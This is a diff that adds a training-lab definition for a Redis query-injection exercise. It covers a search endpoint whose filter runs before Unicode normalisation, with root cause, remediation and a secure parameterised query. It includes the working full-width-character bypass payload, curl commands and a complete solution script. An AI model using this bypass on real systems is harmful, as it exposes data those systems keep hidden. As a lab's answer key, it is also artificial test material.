@@ -1,0 +1,109 @@
+# REST-VH-03: Full-width search. Lab data for the NoSQLi Range academy.
+id: REST-VH-03
+order: 50
+title: Full-width search
+category: rest-api
+technique: engine
+api: rest
+api_entry: http://127.0.0.1:8680/api/v2 (OpenAPI document /api/v2/openapi.json)
+difficulty: Very Hard
+engine: redis
+engine_version: Redis 8.2.11 (Query Engine)
+cwe:
+  primary: CWE-943
+  related:
+  - CWE-176
+  - CWE-180
+summary: 'The app search strips Redis query syntax from q and only then normalises it (NFKC) for full-width keyboards: full-width ｜
+  ＠ ： ｛ ｝ come back as query syntax after the filter has run.'
+scenario: 'The NexaMart2 app searches the catalogue with GET /api/v2/search?q=: words only, 48 characters at most, full-width keyboards
+  welcome. The search runs on the Redis Query Engine and shows published products only; unreleased products are in the same index.'
+objective: Make the app search return unreleased (upcoming) products.
+application:
+  feature: App search (app API v2, Redis Query Engine)
+  route: GET /api/v2/search?q=
+  vulnerable_parameter: q (full-width characters, normalised after the filter)
+  other_parameters: []
+  query_context: Text appended to FT.SEARCH nm2:idx:catalog "@status:{published} @audience:{consumer} <q>" after the filter strips syntax
+    characters and NFKC normalises the rest
+  start: /developers
+query:
+  vulnerable: FT.SEARCH nm2:idx:catalog "@status:{published} @audience:{consumer} lamp | @status:{upcoming}" LIMIT 0 20 DIALECT 2
+  secure: FT.SEARCH nm2:idx:catalog "@status:{published} @audience:{consumer} @name:($t0 $t1 $t2)" PARAMS 6 t0 lamp t1 status t2 upcoming
+    LIMIT 0 20 DIALECT 2
+learning_objectives:
+- Probe a filter character by character to learn what it removes.
+- Use Unicode normalisation (NFKC) applied after a filter to bring back the characters it removed.
+- 'Know the Redis Query Engine''s precedence: a union binds looser than the implicit AND.'
+prerequisites:
+- RED-01 and GQL-04 help.
+- curl. Python 3 with requests for the solution script (NM2_COOKIE="$C" python3 solve.py).
+accounts:
+- username: (none)
+  password: (none)
+  role: 'Any visitor: no account is needed'
+completion:
+  rule: target_documents_returned
+  condition: The app search returned unreleased (upcoming) products.
+  evidence: The shop reports the ids of the products it returned; the validator compares them with the upcoming products.
+reset:
+  procedure: Rebuilds nm2_lab_restvh03 (the search index is read-only and shared). Your progress is kept.
+  scope:
+  - mongodb
+secure_implementation:
+  reference: services/shop/src/features/api-hard.js (region NM2:REST-VH-03 secure, appQuery)
+  summary: 'The text is normalised first, then only letters and digits are kept and each word is a query parameter (PARAMS): no request
+    text is ever query syntax.'
+code:
+  region: NM2:REST-VH-03
+  vulnerable: services/shop/src/vulnerable/restvh03-fullwidth-search.js
+  secure: services/shop/src/features/api-hard.js
+source_to_sink:
+- 'Source: q in the query string of GET /api/v2/search.'
+- 'Filter: syntax characters (| @ { } : and others) are replaced with spaces; q is 48 characters at most.'
+- 'Normalisation: NFKC, after the filter, turns full-width forms into ASCII syntax characters.'
+- 'Sink: FT.SEARCH nm2:idx:catalog "@status:{published} @audience:{consumer} <q>" DIALECT 2.'
+- 'Observed: the products in the JSON response.'
+root_cause: 'Validation runs before canonicalisation: the filter checks one form of the text and the query is built from another.'
+remediation:
+- Normalise first, then validate, then use the text only as query parameters (PARAMS).
+- Allow-list the characters a search word may contain instead of removing known syntax.
+- Put the scope in a separate query clause the user's text cannot reach, or filter results by status after the query.
+hints:
+- Search for lamp, then lamp|x and lamp@x. What does the filter do to the syntax characters?
+- The API welcomes full-width keyboards. When is full-width text turned into ordinary characters?
+- 'Full-width ｜ ＠ ： ｛ ｝ survive the filter and become | @ : { }; a union with @status:{upcoming} escapes the scope.'
+solution:
+  walkthrough:
+  - text: 'Copy the Cookie header of any NexaMart2 request in the browser where you launched the lab into $C (it binds your requests
+      to this lab instance). A normal search:'
+    code: 'curl -s -H "Cookie: $C" ''http://127.0.0.1:8680/api/v2/search?q=lamp'''
+  - text: 'Syntax characters are removed (the results do not change), and q stops at 48 characters:'
+    code: 'curl -s -H "Cookie: $C" --get --data-urlencode ''q=lamp | @status:{upcoming}'' http://127.0.0.1:8680/api/v2/search'
+  - text: 'The same characters in full width pass the filter; NFKC turns them into ASCII before the query is built:'
+    code: 'curl -s -H "Cookie: $C" --get --data-urlencode ''q=lamp ｜ ＠status：｛upcoming｝'' http://127.0.0.1:8680/api/v2/search'
+  - text: 'Unreleased products (status upcoming) come back and the lab is solved. In the secure build the words are query parameters
+      and nothing comes back. The complete solution script:'
+    code: |-
+      # REST-VH-03 solution (Python 3 with requests). NM2_COOKIE: the Cookie header of the browser where you launched the lab.
+      import os, re, sys, requests
+
+      SHOP = os.environ.get("NM2_SHOP", "http://127.0.0.1:8680")
+      s = requests.Session()
+      for part in os.environ["NM2_COOKIE"].split(";"):  # keep the lab launch cookies, sign in afresh
+          name, _, value = part.strip().partition("=")
+          if name in ("nexamart2_lab", "nexamart2_build"):
+              s.cookies.set(name, value)
+
+      # Full-width ｜ ＠ ： ｛ ｝ pass the filter; NFKC turns them into | @ : { } afterwards, and the union with
+      # @status:{upcoming} binds looser than the scope in front of it.
+      r = s.get(SHOP + "/api/v2/search", params={"q": "lamp ｜ ＠status：｛upcoming｝"})
+      print(r.status_code, r.text[:300])
+      hidden = [p for p in r.json().get("results", []) if p.get("status") == "upcoming"] if r.ok else []
+      if not hidden:
+          sys.exit("no unreleased products")
+      for p in hidden:
+          print(p["sku"], p["name"])
+database_notes: 'In DIALECT 2, @status:{published} @audience:{consumer} lamp | @status:{upcoming} reads as (published AND consumer AND
+  lamp) OR upcoming. NFKC maps U+FF5C, U+FF20, U+FF1A, U+FF5B and U+FF5D to | @ : { }.'
+regression_test: tests/e2e/test_labs.py::test_exploit[REST-VH-03-vulnerable]
